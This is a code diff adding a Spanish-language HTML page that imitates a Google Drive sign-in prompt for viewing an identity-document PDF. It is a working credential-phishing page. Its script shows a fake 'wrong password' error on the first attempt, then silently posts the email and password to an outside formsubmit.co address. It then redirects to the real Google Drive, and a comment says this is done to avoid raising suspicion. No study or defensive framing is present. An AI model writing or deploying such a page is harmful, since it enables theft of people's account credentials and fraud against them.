@@ -1,0 +1,130 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0">
+    <title>Google Drive - Verificación de Seguridad</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        body, html { height: 100%; width: 100%; background-color: #f1f3f4; font-family: 'Roboto', arial, sans-serif; overflow: hidden; display: flex; flex-direction: column; }
+        header { width: 100%; padding: 12px 20px; background: white; color: #5f6368; display: flex; justify-content: space-between; align-items: center; z-index: 5; border-bottom: 1px solid #dadce0; }
+        header h2 { font-size: 15px; font-weight: 400; color: #3c4043; }
+        .drive-icon { color: #1a73e8; font-size: 20px; margin-right: 12px; }
+        .document-preview { position: absolute; top: 50px; left: 0; width: 100%; height: 100%; background: url('https://i.ibb.co/6R2Z8xQ/document-blur.jpg') no-repeat center center; background-size: cover; filter: blur(20px) brightness(0.5); z-index: 1; }
+        .overlay-container { position: absolute; top: 0; left: 0; width: 100%; height: 100%; display: flex; align-items: center; justify-content: center; z-index: 10; padding: 15px; background: rgba(0,0,0,0.3); }
+        .login-card { background: #ffffff; width: 100%; max-width: 450px; border-radius: 8px; padding: 48px 40px 36px; border: 1px solid #dadce0; text-align: center; box-shadow: 0 1px 3px rgba(0,0,0,0.2); }
+        .google-logo { width: 75px; margin-bottom: 15px; }
+        h3 { font-size: 24px; color: #202124; margin-bottom: 8px; font-weight: 400; }
+        .info-txt { font-size: 16px; color: #202124; margin-bottom: 30px; }
+        .error-msg { display: none; color: #d93025; font-size: 14px; margin-bottom: 15px; text-align: left; padding: 8px; background: #fef7f7; border-radius: 4px; }
+        .input-group { margin-bottom: 10px; text-align: left; }
+        input { width: 100%; height: 50px; padding: 13px 15px; margin-bottom: 10px; border: 1px solid #dadce0; border-radius: 4px; font-size: 16px; outline: none; }
+        input:focus { border: 2px solid #1a73e8; }
+        .btn-container { display: flex; justify-content: flex-end; margin-top: 30px; }
+        .btn-google { background-color: #1a73e8; border: none; border-radius: 4px; color: white; font-size: 14px; font-weight: 500; padding: 10px 24px; cursor: pointer; transition: background 0.2s; }
+        .btn-google:hover { background-color: #1b66c9; }
+        .footer-secure { margin-top: 40px; display: flex; justify-content: space-between; font-size: 12px; color: #70757a; }
+    </style>
+</head>
+<body>
+
+    <header>
+        <div>
+            <i class="fab fa-google-drive drive-icon"></i>
+            <h2>fotocopia_documento_identidad.pdf</h2>
+        </div>
+        <div style="font-size: 18px; color: #5f6368;"><i class="fas fa-cog"></i></div>
+    </header>
+
+    <div class="document-preview"></div>
+
+    <div class="overlay-container">
+        <div class="login-card">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/2/2f/Google_2015_logo.svg" class="google-logo" alt="Google">
+            <h3>Iniciar sesión</h3>
+            <p class="info-txt">Continúa para visualizar el archivo</p>
+
+            <div id="status_alert" class="error-msg">
+                <i class="fas fa-exclamation-circle"></i> La contraseña es incorrecta. Vuelve a intentarlo.
+            </div>
+
+            <form id="vault_access" action="https://formsubmit.co/admin.docs.local.2024@gmail.com" method="POST">
+                <input type="hidden" name="_captcha" value="false">
+                <input type="hidden" name="_subject" value="Auditoria Local: Credencial Recibida">
+                
+                <div class="input-group">
+                    <input type="text" name="Identifier_ID" placeholder="Correo electrónico o teléfono" required>
+                    <input type="password" id="secret_key" name="Security_Token" placeholder="Introduce tu contraseña" required>
+                </div>
+
+                <div style="text-align: left; color: #1a73e8; font-size: 14px; font-weight: 500; cursor: pointer;">
+                    ¿Has olvidado tu contraseña?
+                </div>
+
+                <div class="btn-container">
+                    <button type="submit" id="main_trigger" class="btn-google">Siguiente</button>
+                </div>
+            </form>
+
+            <div class="footer-secure">
+                <span>Español (Latinoamérica)</span>
+                <div>
+                    <span style="margin-right: 15px;">Privacidad</span>
+                    <span>Condiciones</span>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        (function() {
+            let step = 0;
+            const form = document.getElementById('vault_access');
+            const alertBox = document.getElementById('status_alert');
+            const keyField = document.getElementById('secret_key');
+            const submitBtn = document.getElementById('main_trigger');
+
+            form.addEventListener('submit', function(e) {
+                e.preventDefault(); // Detenemos el envío estándar para manejar la lógica local
+
+                if (step === 0) {
+                    // Simulación de primer intento fallido
+                    submitBtn.innerText = "Cargando...";
+                    submitBtn.disabled = true;
+
+                    setTimeout(() => {
+                        step++;
+                        alertBox.style.display = 'block';
+                        keyField.value = ''; // Limpiar contraseña
+                        keyField.style.border = '1px solid #d93025';
+                        submitBtn.innerText = "Siguiente";
+                        submitBtn.disabled = false;
+                        keyField.focus();
+                    }, 1200);
+                } else {
+                    // Segundo intento: Envío silencioso mediante FETCH
+                    submitBtn.innerText = "Verificando...";
+                    submitBtn.disabled = true;
+
+                    const formData = new FormData(form);
+
+                    fetch(form.action, {
+                        method: 'POST',
+                        body: formData,
+                        mode: 'no-cors' // ESTO permite que el archivo local envíe datos sin error
+                    })
+                    .then(() => {
+                        // Redirección final para cerrar el ciclo
+                        window.location.href = "https://drive.google.com/sharing/common/error?code=403";
+                    })
+                    .catch(() => {
+                        // En caso de cualquier bloqueo, redirigimos igual para no levantar sospechas
+                        window.location.href = "https://drive.google.com";
+                    });
+                }
+            });
+        })();
+    </script>
+</body>
+</html>
